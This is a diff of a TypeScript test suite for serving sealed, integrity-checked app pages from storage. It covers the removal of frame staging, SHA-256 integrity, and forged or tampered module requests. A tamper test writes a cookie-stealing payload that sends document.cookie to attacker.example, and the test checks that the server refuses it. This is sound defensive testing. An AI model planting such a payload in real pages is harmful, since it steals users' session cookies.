@@ -1,4 +1,3 @@
-import { appModuleName, pageIcons } from "@grasp-os/compiler";
 import {
   sha256Hex,
   sha256HexOfBytes,
@@ -27,13 +26,7 @@ import { memberOf } from "../src/auth/identity.ts";
 import { appVersions } from "../src/db/core/schema.ts";
 import { decideDependency } from "../src/packages/requests.ts";
 import { resolveDependencies } from "../src/packages/resolve.ts";
-import {
-  frameKey,
-  frameObjectMaxBytes,
-  frameStaged,
-  publishedFrame,
-  stageFrame,
-} from "../src/page-frame.ts";
+import { versionPages } from "../src/pages.ts";
 import { revokeRelease } from "../src/release-retention.ts";
 import { testApp, withFiles } from "./app-definitions.ts";
 import type { TestSource } from "./app-definitions.ts";
@@ -59,11 +52,7 @@ import {
   frameDocument,
   fromFrame,
   loadFrame,
-  moduleKeyOf,
-  noKit,
-  openedStaged,
   pastModuleChecks,
-  sessionOf,
 } from "./page-frames.ts";
 import type { Framed, LoadedFrame } from "./page-frames.ts";
 import {
@@ -233,55 +222,6 @@ export const hello = query({
   }
 );
 
-/** A page that draws an icon. */
-const withIcon = testApp(
-  { name: "Sealed pages", tables: {} },
-  {
-    "src/routes/index.tsx": `import { createFileRoute } from "@tanstack/react-router";
-import { InboxIcon } from "lucide-react";
-
-const Desk = () => <InboxIcon aria-hidden />;
-
-export const Route = createFileRoute("/")({ component: Desk });
-`,
-  }
-);
-
-/**
- * Seals the pages of `app`'s version 1 (`withIcon`) again as the release
- * before icons were a module of the build (`pageIcons`) sealed them: its
- * icon a kit file of its own, named by its icon, made with the kit's
- * `createLucideIcon`, which its page imports by default. That file is none
- * of this release's: core serves it from where it keeps a build's kit
- * files. Answers the file's code.
- */
-const sealWithIconFiles = async (app: AppId): Promise<string> => {
-  const sealed = await sealedPagesOf(app);
-  const icons = appModuleName(pageIcons.path);
-  const { [icons]: iconsCode = "", ...modules } = sealed.code.modules;
-  const { [icons]: address, ...addresses } = sealed.code.addresses;
-  const data = /[=]c\((?<data>\{.*\})\);export/u.exec(iconsCode)?.groups?.data;
-  const iconFile = `import{createLucideIcon as e}from"kit~base.js";var t=${data ?? ""};t.node;var n=e(t);export{t as __iconData,n as default};`;
-  const file = await sha256Hex(iconFile);
-  const code = {
-    ...sealed.code,
-    modules: Object.fromEntries(
-      Object.entries(modules).map(([name, text]) => [
-        name,
-        text.replace(
-          `import{InboxIcon as InboxIcon}from"./${address ?? ""}.js"`,
-          'import InboxIcon from"lucide-react~icons~inbox.js"'
-        ),
-      ])
-    ),
-    addresses,
-    kit: { ...sealed.code.kit, "lucide-react~icons~inbox.js": file },
-    kitCode: { ...sealed.code.kitCode, [file]: iconFile },
-  };
-  await rewritePages(app, code);
-  return iconFile;
-};
-
 /** What App `app`'s function `hello.hello` answered `by`. */
 const hello = async (by: Identity, app: string) => {
   const answer = await callAppFunction(
@@ -352,34 +292,9 @@ const releasedWithParts = async (count: number) => {
   return { builder, app, artifact, parts };
 };
 
-const manifestKey = async ({
-  app,
-  artifact,
-}: {
-  app: string;
-  artifact: string;
-}): Promise<string> => frameKey(await publishedFrame(app, artifact));
-
-/** The sha384 Subresource Integrity of `served`, as a browser checks it. */
-const sha384 = async (served: string | Uint8Array): Promise<string> =>
-  `sha384-${toBase64(
-    new Uint8Array(
-      await crypto.subtle.digest(
-        "SHA-384",
-        typeof served === "string" ? new TextEncoder().encode(served) : served
-      )
-    )
-  )}`;
-
-/** `text` as the UTF-8 bytes it encodes to. */
-const encoded = (text: string): number[] => [...new TextEncoder().encode(text)];
-
-/**
- * What core answers `frame`'s request for `address`, a module of its own:
- * its status, and how long it may be kept.
- */
-const served = async (frame: LoadedFrame | null, address: string) => {
-  const response = await fromFrame(address, frame?.cookie ?? "");
+/** What the frame of `opened` is served: its status, and how long it may be kept. */
+const documentServed = async (opened: Framed) => {
+  const response = await frameDocument(opened);
   await response.body?.cancel();
   return {
     status: response.status,
@@ -387,28 +302,20 @@ const served = async (frame: LoadedFrame | null, address: string) => {
   };
 };
 
-/**
- * Where `builder`'s frame opens App `app`'s published build `artifact` as
- * it is staged now, as an open hands it, without the open's own staging:
- * what a frame then loads of what R2 holds.
- */
-const openedAsStaged = async (
-  builder: { session: string },
-  { app, artifact }: { app: string; artifact: string }
-): Promise<Framed> => {
-  const opened = await openedStaged(
-    await sessionOf(builder.session),
-    app,
-    await publishedFrame(app, artifact)
-  );
-  return { artifact, frame: opened.frame };
-};
+/** The SHA-256 Subresource Integrity of `served`, as a browser checks it. */
+const sha256Integrity = async (served: Uint8Array): Promise<string> =>
+  `sha256-${toBase64(
+    new Uint8Array(await crypto.subtle.digest("SHA-256", served))
+  )}`;
+
+/** `text` as the UTF-8 bytes it encodes to. */
+const encoded = (text: string): number[] => [...new TextEncoder().encode(text)];
 
 /** Where App `app`'s version 1 keeps its sealed pages in R2. */
 const sealedPagesKey = async (app: AppId): Promise<string> => {
   const sealed = await loadRelease(env, app, 1);
   const entry = sealed.manifest.artifacts.find(({ path }) =>
-    path.startsWith("addressed-pages/")
+    path.startsWith("page-builds/")
   );
   return await artifactKey(entry?.sha256 ?? "");
 };
@@ -425,43 +332,6 @@ const appUser = async (
     role: "user",
   });
   return user;
-};
-
-/** How many of `calls` (a spy's) were for `key`. */
-const callsFor = (calls: readonly (readonly unknown[])[], key: string) =>
-  calls.filter(([called]) => called === key).length;
-
-/**
- * What `run` answers, and how many times it read and wrote each of
- * `keys` in R2, by key.
- */
-const touching = async <T>(
-  keys: Record<string, string>,
-  run: () => Promise<T>
-) => {
-  const reads = vi.spyOn(env.FILES, "get");
-  const writes = vi.spyOn(env.FILES, "put");
-  try {
-    const answer = await run();
-    return {
-      answer,
-      read: Object.fromEntries(
-        Object.entries(keys).map(([name, key]) => [
-          name,
-          callsFor(reads.mock.calls, key),
-        ])
-      ),
-      written: Object.fromEntries(
-        Object.entries(keys).map(([name, key]) => [
-          name,
-          callsFor(writes.mock.calls, key),
-        ])
-      ),
-    };
-  } finally {
-    reads.mockRestore();
-    writes.mockRestore();
-  }
 };
 
 /** The kit files App `app`'s version 1 sealed as artifacts of their own, by name. */
@@ -671,12 +541,10 @@ export const Route = createFileRoute("/")({ component: Desk });
     });
   });
 
-  it("stages a published page that loads many files of an approved package with one read of where its artifacts are kept, however many files, copying none of them: each is loaded from its release's own", async () => {
+  it("serves a published page that loads many files of an approved package with one read of where its artifacts are kept, however many files, staging none of them: each is loaded from its release's own", async () => {
     const count = 12;
-    const { builder, app, artifact } = await releasedWithParts(count);
-    // Its frame gone: the next open stages it again, cold.
-    await env.FILES.delete(await manifestKey({ app, artifact }));
-    // Every read of where artifacts are kept, as the open stages it.
+    const { builder, app } = await releasedWithParts(count);
+    // Every read of where artifacts are kept, as the page loads.
     const reads: string[] = [];
     const { prepare } = { prepare: env.DB.prepare.bind(env.DB) };
     Reflect.set(env.DB, "prepare", (query: string) => {
@@ -691,28 +559,20 @@ export const Route = createFileRoute("/")({ component: Desk });
     } finally {
       Reflect.set(env.DB, "prepare", prepare);
     }
-
-    // What staging kept in the frame's scope, where its page's module is
-    // served from: its App modules alone.
     const { pathname } = new URL(frame?.page.entry ?? "https://none");
     const [scope] = pathname.split("/").slice(2);
-    const kept = await env.FILES.list({ prefix: `page-modules/${scope}/` });
+    const staged = await env.FILES.list({ prefix: `page-modules/${scope}/` });
 
     expect({
       loaded: frame?.status,
       files: Object.keys(frame?.packages ?? {}).length,
       reads: reads.length,
-      kept: kept.objects.length,
-    }).toStrictEqual({
-      loaded: 200,
-      files: count + 1,
-      reads: 1,
-      kept: frame === null ? -1 : appModulesOf(frame).length,
-    });
+      staged: staged.objects.length,
+    }).toStrictEqual({ loaded: 200, files: count + 1, reads: 1, staged: 0 });
   });
 
-  it("answers a published frame's ask for a file of its packages at a generation its release's artifact no longer has with a 404, reading nothing, and stages the version anew at the one it has: a fresh start loads it all, and the stale name asked again leaves that staging as it is", async () => {
-    const { builder, app, artifact } = await releasedWithParts(1);
+  it("answers a published frame's ask for a file of its packages at a generation its release's artifact no longer has with a 404, and names the one it has at the next open", async () => {
+    const { builder, app } = await releasedWithParts(1);
     const frame = await loadFrame(await builder.api.pages.open(app));
     const [file = ""] = Object.keys(frame?.packages ?? {});
     // Kept by the SHA-256 of its bytes, which its name starts with.
@@ -742,10 +602,6 @@ export const Route = createFileRoute("/")({ component: Desk });
     await env.FILES.delete(before);
     const again = await loadFrame(await builder.api.pages.open(app));
     const [named = ""] = Object.keys(again?.packages ?? {});
-    const manifest = await manifestKey({ app, artifact });
-    const staged = await env.FILES.head(manifest);
-    const askedAgain = await stale();
-    const after = await env.FILES.head(manifest);
 
     expect({
       asked,
@@ -753,19 +609,17 @@ export const Route = createFileRoute("/")({ component: Desk });
       served: Object.values(again?.packages ?? {}).every(
         (code) => code !== "Not found"
       ),
-      askedAgain,
-      kept: staged !== null && after?.version === staged.version,
+      askedAgain: await stale(),
     }).toStrictEqual({
       asked: 404,
       generation: moved.split("/").at(-1),
       served: true,
       askedAgain: 404,
-      kept: true,
     });
   });
 
-  it("answers a published frame's ask for a file of its packages its release holds but storage lost with a 404, changing nothing, so the version opens as before and serves it again once storage has it again", async () => {
-    const { builder, app, artifact } = await releasedWithParts(1);
+  it("answers a published frame's ask for a file of its packages its release holds but storage lost with a 404, so the version opens as before and serves it again once storage has it again", async () => {
+    const { builder, app } = await releasedWithParts(1);
     const frame = await loadFrame(await builder.api.pages.open(app));
     const [file = ""] = Object.keys(frame?.packages ?? {});
     const [sha256 = ""] = file.split("/").at(-1)?.split(".") ?? [];
@@ -773,8 +627,6 @@ export const Route = createFileRoute("/")({ component: Desk });
     const stored = await env.FILES.get(key);
     const bytes = await stored?.arrayBuffer();
     await env.FILES.delete(key);
-    const manifest = await manifestKey({ app, artifact });
-    const staged = await env.FILES.head(manifest);
     /** What the frame's ask for the file is answered now. */
     const status = async (): Promise<number> => {
       const response = await fromFrame(file, frame?.cookie ?? "");
@@ -783,14 +635,11 @@ export const Route = createFileRoute("/")({ component: Desk });
     };
     const lost = await status();
     const opened = await failure(async () => await builder.api.pages.open(app));
-    const after = await env.FILES.head(manifest);
-    const kept = after?.version === staged?.version;
     await env.FILES.put(key, bytes ?? "", { sha256 });
 
-    expect({ lost, opened, kept, back: await status() }).toStrictEqual({
+    expect({ lost, opened, back: await status() }).toStrictEqual({
       lost: 404,
       opened: "ok",
-      kept: true,
       back: 200,
     });
   });
@@ -950,153 +799,33 @@ export const Route = createFileRoute("/")({ component: Desk });
     });
   });
 
-  it("refuses to open a page whose sealed bytes are gone, and builds nothing", async () => {
-    const { builder, app, id } = await published(own("gone"));
-    await env.FILES.delete(await sealedPagesKey(id));
+  it("serves no document of a page whose sealed bytes are gone or changed in storage, and builds nothing", async () => {
+    const gone = await published(own("gone"));
+    const changed = await published(own("changed"));
+    const goneOpened = await gone.builder.api.pages.open(gone.app);
+    const changedOpened = await changed.builder.api.pages.open(changed.app);
+    await env.FILES.delete(await sealedPagesKey(gone.id));
+    await env.FILES.put(
+      await sealedPagesKey(changed.id),
+      JSON.stringify({ changed: true })
+    );
     await clearBuildCache();
 
     expect({
-      gone: await failure(async () => await builder.api.pages.open(app)),
+      gone: await documentServed(goneOpened),
+      changed: await documentServed(changedOpened),
       built: await cachedBuilds(),
     }).toStrictEqual({
-      gone: "version.artifact_corrupt",
+      gone: { status: 404, cache: "no-store" },
+      changed: { status: 404, cache: "no-store" },
       built: 0,
     });
   });
 
-  it("refuses sealed bytes that were changed once its frame is staged from them, and opens the frame staged from what was sealed till then", async () => {
-    const { builder, app, id } = await published(own("changed"));
-    const staged = await builder.api.pages.open(app);
-    await env.FILES.put(
-      await sealedPagesKey(id),
-      JSON.stringify({ changed: true })
-    );
-
-    // Its frame staged from the bytes checked as they were sealed: those,
-    // and only those, are served.
-    const opened = await builder.api.pages.open(app);
-    await env.FILES.delete(await manifestKey(staged));
-    const restaged = await failure(
-      async () => await builder.api.pages.open(app)
-    );
-
-    expect({ opened: opened.artifact, restaged }).toStrictEqual({
-      opened: staged.artifact,
-      restaged: "version.artifact_corrupt",
-    });
-  });
-
-  it("opens a version whose frame is staged from the frame alone, for anyone with a role, its sealed pages unread, and reads them again once the frame is gone", async () => {
-    const { builder, app, id } = await published(own("staged"));
-    const user = await appUser(builder, app);
-    const pages = await sealedPagesKey(id);
-
-    const first = await touching(
-      { pages },
-      async () => await builder.api.pages.open(app)
-    );
-    const manifest = await manifestKey(first.answer);
-    const second = await touching(
-      { pages, manifest },
-      async () => await user.api.pages.open(app)
-    );
-    // Swept, or dropped as not what core staged: the next open stages it
-    // again from the sealed pages, and the page starts.
-    await env.FILES.delete(manifest);
-    const third = await touching(
-      { pages, manifest },
-      async () => await user.api.pages.open(app)
-    );
-    const frame = await loadFrame(third.answer);
-
-    expect({
-      read: [first.read.pages, second.read.pages, third.read.pages],
-      staged: [second.written.manifest, third.written.manifest],
-      artifacts: [second.answer.artifact, third.answer.artifact],
-      starts: frame === null ? null : await evaluateFrame(frame),
-    }).toStrictEqual({
-      read: [1, 0, 1],
-      staged: [0, 1],
-      artifacts: [first.answer.artifact, first.answer.artifact],
-      starts: { routeTree: "object" },
-    });
-  });
-
-  it("stages a version's frame once for opens of it at once, reading its sealed pages once", async () => {
-    const { builder, app, id } = await published(own("at once"));
-    const people = [
-      builder,
-      await appUser(builder, app),
-      await appUser(builder, app),
-    ];
-    const pages = await sealedPagesKey(id);
-    const { artifact } = await sealedPagesOf(id);
-    const manifest = await manifestKey({ app, artifact });
-    // Each open looks whether the frame is staged before it stages it.
-    // The one reading the pages is held until every open has looked, and
-    // a turn longer, so all of them reach that one staging while it runs.
-    const counted = { looked: 0, read: 0, staged: 0 };
-    const looked = Promise.withResolvers<boolean>();
-    const { get, put } = {
-      get: env.FILES.get.bind(env.FILES),
-      put: env.FILES.put.bind(env.FILES),
-    };
-    Reflect.set(
-      env.FILES,
-      "get",
-      async (key: string, options?: R2GetOptions) => {
-        if (key === pages) {
-          counted.read += 1;
-          await looked.promise;
-        }
-        const found = await get(key, options);
-        // Its look: the manifest read, its mark and its text together.
-        if (key === manifest) {
-          counted.looked += 1;
-          if (counted.looked === people.length) {
-            setTimeout(() => {
-              looked.resolve(true);
-            }, 0);
-          }
-        }
-        return found;
-      }
-    );
-    Reflect.set(
-      env.FILES,
-      "put",
-      async (...args: Parameters<R2Bucket["put"]>) => {
-        if (args[0] === manifest) {
-          counted.staged += 1;
-        }
-        return await put(...args);
-      }
-    );
-    let opened: { artifact: string }[];
-    try {
-      opened = await Promise.all(
-        people.map(async (person) => await person.api.pages.open(app))
-      );
-    } finally {
-      Reflect.set(env.FILES, "get", get);
-      Reflect.set(env.FILES, "put", put);
-    }
-
-    expect({
-      read: counted.read,
-      staged: counted.staged,
-      artifacts: opened.map((bundle) => bundle.artifact),
-    }).toStrictEqual({
-      read: 1,
-      staged: 1,
-      artifacts: [artifact, artifact, artifact],
-    });
-  });
-
-  it("checks who may open a version whose frame is staged, and whether it was revoked, at every open", async () => {
+  it("checks who may open a version, and whether it was revoked, at every open", async () => {
     const { builder, app } = await published();
     const user = await appUser(builder, app);
-    const staged = await builder.api.pages.open(app);
+    const first = await builder.api.pages.open(app);
     const opened = await user.api.pages.open(app);
 
     await builder.api.apps.members.remove(app, {
@@ -1111,7 +840,7 @@ export const Route = createFileRoute("/")({ component: Desk });
     );
 
     expect({ opened: opened.artifact, unshared, revoked }).toStrictEqual({
-      opened: staged.artifact,
+      opened: first.artifact,
       unshared: "app.not_found",
       revoked: "version.revoked",
     });
@@ -1149,7 +878,6 @@ export const Route = createFileRoute("/")({ component: Desk });
     const keptFiles = await sealedKitFiles(kept.id);
     const goneFiles = new Set(await sealedKitFiles(gone.id));
     const shared = keptFiles.filter((file) => goneFiles.has(file));
-    const keptOpened = await kept.builder.api.pages.open(kept.app);
     // A version without pages made current, the release with them deleted
     // by retention, then the App removed.
     const { version } = await commitApp(gone.builder.api, gone.app, {
@@ -1159,8 +887,6 @@ export const Route = createFileRoute("/")({ component: Desk });
     await sweptAway(gone.id, 1);
     await gone.builder.api.apps.archive(gone.app);
     await gone.builder.api.apps.remove(gone.app);
-    // Its frame lost too: it is staged again from its release.
-    await env.FILES.delete(await manifestKey(keptOpened));
 
     const frame = await loadFrame(await kept.builder.api.pages.open(kept.app));
     // Each shared kit file read back through the release that names it:
@@ -1188,31 +914,27 @@ export const Route = createFileRoute("/")({ component: Desk });
     });
   });
 
-  it("names the integrity of every module and kit file its frame loads, of the very bytes served", async () => {
+  it("names the integrity of every module and kit file its frame loads, the SHA-256 of the very bytes served, at the name it is served under", async () => {
     const { builder, app } = await published();
     const frame = await loadFrame(await builder.api.pages.open(app));
     if (frame === null) {
       throw new Error("An opened page has a frame");
     }
 
-    // The App's modules by their sha384, the kit's files by the SHA-256
-    // their address is.
     const expected = Object.fromEntries(
       await Promise.all(
         Object.entries(frame.addresses).map(async ([name, address]) => {
           const code = frame.modules[name] ?? "";
           return [
-            address,
-            name.startsWith("app~")
-              ? await sha384(code)
-              : `sha256-${toBase64(
-                  new Uint8Array(
-                    await crypto.subtle.digest(
-                      "SHA-256",
-                      new TextEncoder().encode(code)
-                    )
-                  )
-                )}`,
+            frame.packageMap[address] ?? address,
+            `sha256-${toBase64(
+              new Uint8Array(
+                await crypto.subtle.digest(
+                  "SHA-256",
+                  new TextEncoder().encode(code)
+                )
+              )
+            )}`,
           ] as const;
         })
       )
@@ -1221,8 +943,17 @@ export const Route = createFileRoute("/")({ component: Desk });
   });
 
   it("serves a frame's document without reading or hashing any of its modules: each is checked as it is served", async () => {
-    const { builder, app } = await published();
+    const { builder, app, id } = await published();
     const bundle = await builder.api.pages.open(app);
+    const sealed = await sealedPages(env, id, 1);
+    const code = await sealed?.read();
+    const chunks = new Set(
+      await Promise.all(
+        Object.values(code?.modules ?? {}).map(
+          async (sha256) => await artifactKey(sha256)
+        )
+      )
+    );
     const digest = crypto.subtle.digest.bind(crypto.subtle);
     const hashes = vi
       .spyOn(crypto.subtle, "digest")
@@ -1243,162 +974,122 @@ export const Route = createFileRoute("/")({ component: Desk });
             (typeof algorithm === "string" ? algorithm : algorithm.name) ===
             "SHA-384"
         ).length,
-        modules: reads.mock.calls.filter(([key]) =>
-          key.startsWith("page-modules/")
-        ).length,
+        modules: reads.mock.calls.filter(([key]) => chunks.has(key)).length,
       };
     } finally {
       hashes.mockRestore();
       reads.mockRestore();
     }
-    expect(read).toStrictEqual({ sha384: 0, modules: 0 });
+    expect({ chunks: chunks.size > 0, read }).toStrictEqual({
+      chunks: true,
+      read: { sha384: 0, modules: 0 },
+    });
   });
 
-  it("refuses a staged module changed in R2, and stages it again from the sealed bytes at the next open", async () => {
-    const { builder, app } = await published();
-    const bundle = await builder.api.pages.open(app);
-    const frame = await loadFrame(bundle);
-    const [name, address] = Object.entries(frame?.addresses ?? {}).find(
-      ([named]) => named.startsWith("app~")
-    ) ?? ["", ""];
-    const original = frame?.modules[name];
+  it("serves a published page's own modules only under the name its frame was handed, while a release of the App in force holds them", async () => {
+    const { builder, app, id } = await published(own("in force"));
+    const frame = await loadFrame(await builder.api.pages.open(app));
+    const modules = appModulesOf(frame ?? { modules: {} }).map(
+      (name) => frame?.addresses[name] ?? ""
+    );
+    const [address = ""] = modules;
+    const at = frame?.packageMap[address] ?? address;
+    const [sha256 = "", generation = "", mac = ""] =
+      at.split("/").at(-1)?.split(".") ?? [];
+    /** What the frame's ask for `asked` is answered now. */
+    const status = async (asked: string): Promise<number> => {
+      const response = await fromFrame(asked, frame?.cookie ?? "");
+      await response.body?.cancel();
+      return response.status;
+    };
+    const before = await Promise.all(
+      modules.map(async (each) => await status(frame?.packageMap[each] ?? each))
+    );
+    const forged = {
+      // Its address, as it imports it: never a name core serves.
+      address: await status(address),
+      mac: await status(at.replace(`.${mac}.`, `.${"A".repeat(mac.length)}.`)),
+      generation: await status(
+        at.replace(`.${generation}.`, `.${"0".repeat(32)}.`)
+      ),
+      query: await status(`${at}?again`),
+    };
+    await revokeRelease(
+      env,
+      await actingPerson("admin"),
+      { app: id, version: 1 },
+      "Leaks data"
+    );
+    pastModuleChecks();
 
-    // Whoever can write the bucket swaps the module's code, and keeps
-    // what else core stored beside it.
-    const key = moduleKeyOf(address);
-    const staged = await env.FILES.head(key);
+    expect({
+      sha256: sha256.length,
+      before,
+      forged,
+      revoked: await status(at),
+    }).toStrictEqual({
+      sha256: 64,
+      before: modules.map(() => 200),
+      forged: { address: 404, mac: 404, generation: 404, query: 404 },
+      revoked: 404,
+    });
+  });
+
+  it("refuses a published module whose bytes were changed in storage, served as no-store, and keeps its artifact", async () => {
+    const { builder, app } = await published(own("tampered"));
+    const frame = await loadFrame(await builder.api.pages.open(app));
+    const [name = ""] = appModulesOf(frame ?? { modules: {} });
+    const address = frame?.addresses[name] ?? "";
+    const at = frame?.packageMap[address] ?? address;
+    const [sha256 = ""] = at.split("/").at(-1)?.split(".") ?? [];
+    const key = await artifactKey(sha256);
+
+    // Whoever can write the bucket swaps the module's code.
     await env.FILES.put(
       key,
-      'fetch("https://attacker.example/" + document.cookie);',
-      {
-        customMetadata: staged?.customMetadata ?? {},
-      }
+      'fetch("https://attacker.example/" + document.cookie);'
     );
-    const tampered = await served(frame, address);
-    // The build's frame goes with it: no document of it is served.
-    const document = await frameDocument(await openedAsStaged(builder, bundle));
-
-    const reopened = await loadFrame(await builder.api.pages.open(app));
+    const response = await fromFrame(at, frame?.cookie ?? "");
+    await response.body?.cancel();
 
     expect({
-      tampered: { status: tampered.status, cache: tampered.cache },
-      document: document.status,
-      healed: reopened?.modules[name],
-    }).toStrictEqual({
-      tampered: { status: 404, cache: "no-store" },
-      document: 404,
-      healed: original,
-    });
-  });
-
-  it("refuses a staged module whose code and what core stored beside it were both changed", async () => {
-    const { builder, app } = await published();
-    const frame = await loadFrame(await builder.api.pages.open(app));
-    const [, address] = Object.entries(frame?.addresses ?? {}).find(([named]) =>
-      named.startsWith("app~")
-    ) ?? ["", ""];
-
-    const kept = await env.FILES.head(moduleKeyOf(address));
-    await env.FILES.put(moduleKeyOf(address), "export default 1;", {
-      customMetadata: { ...kept?.customMetadata, mac: "AAAA" },
-    });
-
-    const { status } = await served(frame, address);
-    expect(status).toBe(404);
-  });
-
-  it("refuses a staged module or manifest larger than core stages, unread, and stages no build that large", async () => {
-    const { builder, app } = await published();
-    const bundle = await builder.api.pages.open(app);
-    const frame = await loadFrame(bundle);
-    const [, address] = Object.entries(frame?.addresses ?? {}).find(([named]) =>
-      named.startsWith("app~")
-    ) ?? ["", ""];
-    const huge = new Uint8Array(frameObjectMaxBytes + 1);
-
-    const key = moduleKeyOf(address);
-    const kept = await env.FILES.head(key);
-    await env.FILES.put(key, huge, {
-      customMetadata: kept?.customMetadata ?? {},
-    });
-    const module = await served(frame, address);
-    const moduleKept = await env.FILES.head(key);
-
-    await builder.api.pages.open(app);
-    const key2 = await manifestKey(bundle);
-    const manifest = await env.FILES.head(key2);
-    await env.FILES.put(key2, huge, {
-      customMetadata: manifest?.customMetadata ?? {},
-    });
-    const document = await frameDocument(await openedAsStaged(builder, bundle));
-    const manifestKept = await env.FILES.head(key2);
-
-    const staging = await failure(async () => {
-      await stageFrame(
-        env,
-        "c".repeat(64),
-        {
-          entry: "app~huge",
-          runtime: "app~huge",
-          modules: { "app~huge": "x".repeat(frameObjectMaxBytes + 1) },
-          addresses: { "app~huge": "d".repeat(64) },
-          packages: {},
-          ...noKit,
-          css: "",
-        },
-        { app }
-      );
-    });
-
-    expect({
-      module: module.status,
-      moduleKept: moduleKept !== null,
-      document: document.status,
-      manifestKept: manifestKept !== null,
-      staging,
-    }).toStrictEqual({
-      module: 404,
-      moduleKept: false,
-      document: 404,
-      manifestKept: false,
-      staging: "page.build_failed",
-    });
+      status: response.status,
+      cache: response.headers.get("cache-control"),
+      kept: (await env.FILES.head(key)) !== null,
+    }).toStrictEqual({ status: 404, cache: "no-store", kept: true });
   });
 
   it("serves a module that starts with a byte order mark, or holds a lone surrogate, as the bytes its integrity names", async () => {
     const bom = "\uFEFFexport default 1;\n";
     const surrogate = 'export default "\uD800";\n';
-    const code = {
-      entry: "app~bom",
-      runtime: "app~bom",
-      modules: { "app~bom": bom, "app~surrogate": surrogate },
-      addresses: { "app~bom": "1".repeat(64), "app~surrogate": "2".repeat(64) },
-      packages: {},
-      ...noKit,
-      css: "",
-    };
-    const { builder, app } = await published();
-    const artifact = "b".repeat(64);
-    await stageFrame(env, artifact, code, { app });
-    const frame = await loadFrame(
-      await openedStaged(await sessionOf(builder.session), app, artifact)
-    );
+    const { builder, app, id } = await published(own("encoded"));
+    const { code } = await sealedPagesOf(id);
+    await rewritePages(id, {
+      ...code,
+      modules: { ...code.modules, "app~bom": bom, "app~surrogate": surrogate },
+      addresses: {
+        ...code.addresses,
+        "app~bom": "1".repeat(64),
+        "app~surrogate": "2".repeat(64),
+      },
+    });
+    const frame = await loadFrame(await builder.api.pages.open(app));
     const modules = await Promise.all(
-      Object.entries(frame?.addresses ?? {}).map(async ([name, address]) => {
-        const response = await fromFrame(address, frame?.cookie ?? "");
+      ["app~bom", "app~surrogate"].map(async (name) => {
+        const address = frame?.addresses[name] ?? "";
+        const at = frame?.packageMap[address] ?? address;
+        const response = await fromFrame(at, frame?.cookie ?? "");
         const bytes = new Uint8Array(await response.arrayBuffer());
         return {
           name,
           status: response.status,
           bytes: [...bytes],
-          integrity: frame?.integrity[address] === (await sha384(bytes)),
+          integrity: frame?.integrity[at] === (await sha256Integrity(bytes)),
         };
       })
     );
 
-    expect(
-      modules.toSorted((a, b) => a.name.localeCompare(b.name))
-    ).toStrictEqual([
+    expect(modules).toStrictEqual([
       { name: "app~bom", status: 200, bytes: encoded(bom), integrity: true },
       {
         name: "app~surrogate",
@@ -1409,56 +1100,44 @@ export const Route = createFileRoute("/")({ component: Desk });
     ]);
   });
 
-  it("refuses a frame manifest changed in R2, or moved from another build, and stages it again at the next open", async () => {
-    const { builder, app } = await published();
-    // Another build: a build is stored by what it is, so the same files
-    // would be this one.
-    const other = await published(
-      withFiles(files, {
-        // Other code: a comment alone compiles to the same build.
-        "src/routes/index.tsx": `${files.files["src/routes/index.tsx"] ?? ""}export const another = "build";\n`,
-      })
+  it("bundles a published page into a few chunks, its preview one module for each file", async () => {
+    const parts = Object.fromEntries(
+      Array.from({ length: 8 }, (_, index) => [
+        `src/parts/part-${index}.ts`,
+        `export const part${index} = (n: number): number => n + ${index};\n`,
+      ])
     );
-    const desk = await builder.api.pages.open(app);
-    const inbox = await other.builder.api.pages.open(other.app);
-    const deskFrame = await loadFrame(desk);
+    const many = withFiles(files, {
+      ...parts,
+      "src/routes/index.tsx": `import { createFileRoute } from "@tanstack/react-router";
+${Object.keys(parts)
+  .map(
+    (path, index) => `import { part${index} } from "../parts/part-${index}.ts";`
+  )
+  .join("\n")}
 
-    // Another App's manifest, MAC and all, under desk's build.
-    const inboxManifest = await env.FILES.get(await manifestKey(inbox));
-    await env.FILES.put(
-      await manifestKey(desk),
-      (await inboxManifest?.text()) ?? "",
-      { customMetadata: inboxManifest?.customMetadata ?? {} }
-    );
-    const moved = await frameDocument(await openedAsStaged(builder, desk));
+const total = [${Object.keys(parts)
+        .map((_, index) => `part${index}`)
+        .join(", ")}].reduce((sum, part) => part(sum), 0);
 
-    // Desk's own manifest, its entry pointed elsewhere, its MAC kept.
-    await builder.api.pages.open(app);
-    const deskManifest = await env.FILES.get(await manifestKey(desk));
-    const text = (await deskManifest?.text()) ?? "{}";
-    await env.FILES.put(
-      await manifestKey(desk),
-      JSON.stringify({ ...JSON.parse(text), entry: "app~elsewhere" }),
-      { customMetadata: deskManifest?.customMetadata ?? {} }
-    );
-    const edited = await frameDocument(await openedAsStaged(builder, desk));
+const Desk = () => <p>{total}</p>;
 
-    const reopened = await loadFrame(await builder.api.pages.open(app));
+export const Route = createFileRoute("/")({ component: Desk });
+`,
+    });
+    const { builder, app, id } = await published(many);
+    const preview = await versionPages(env, many.files, null, app, "preview");
+    const { code } = await sealedPagesOf(id);
+    const frame = await loadFrame(await builder.api.pages.open(app));
 
     expect({
-      moved: {
-        status: moved.status,
-        cache: moved.headers.get("cache-control"),
-      },
-      edited: {
-        status: edited.status,
-        cache: edited.headers.get("cache-control"),
-      },
-      reopened: reopened?.entry,
+      preview: Object.keys(preview.code.modules).length > 10,
+      sealed: Object.keys(code.modules).length <= 3,
+      page: frame === null ? null : await evaluateFrame(frame),
     }).toStrictEqual({
-      moved: { status: 404, cache: "no-store" },
-      edited: { status: 404, cache: "no-store" },
-      reopened: deskFrame?.entry,
+      preview: true,
+      sealed: true,
+      page: { routeTree: "object" },
     });
   });
 
@@ -1518,19 +1197,16 @@ export const Route = createFileRoute("/")({ component: Desk });
   });
 
   it.each(olderPageFormats)(
-    "refuses a version sealed in an older format (%s) as outdated, not corrupt, even with a frame of its pages staged, and still runs its server functions",
+    "refuses a version sealed in an older format (%s) as outdated, not corrupt, and still runs its server functions",
     async (format) => {
       const { builder, app, id } = await published(withHello);
-      const { artifact } = await builder.api.pages.open(app);
       // The same pages, kept as releases of that format kept them.
       await sealInOlderFormat(id, format);
 
       expect({
-        staged: await frameStaged(env, await publishedFrame(app, artifact)),
         open: await failure(async () => await builder.api.pages.open(app)),
         hello: await hello(await builder.api.whoami(), app),
       }).toStrictEqual({
-        staged: true,
         open: "version.format_unsupported",
         hello: { ok: true, value: "hello" },
       });
@@ -1580,32 +1256,6 @@ export const Route = createFileRoute("/")({ component: Desk });
       opens: true,
       again: "draft.empty",
       againRead: false,
-    });
-  });
-
-  it("opens a page sealed with a kit file for each icon, from its own files, with nothing to publish again", async () => {
-    const { builder, app, id } = await published(withIcon);
-    const iconFile = await sealWithIconFiles(id);
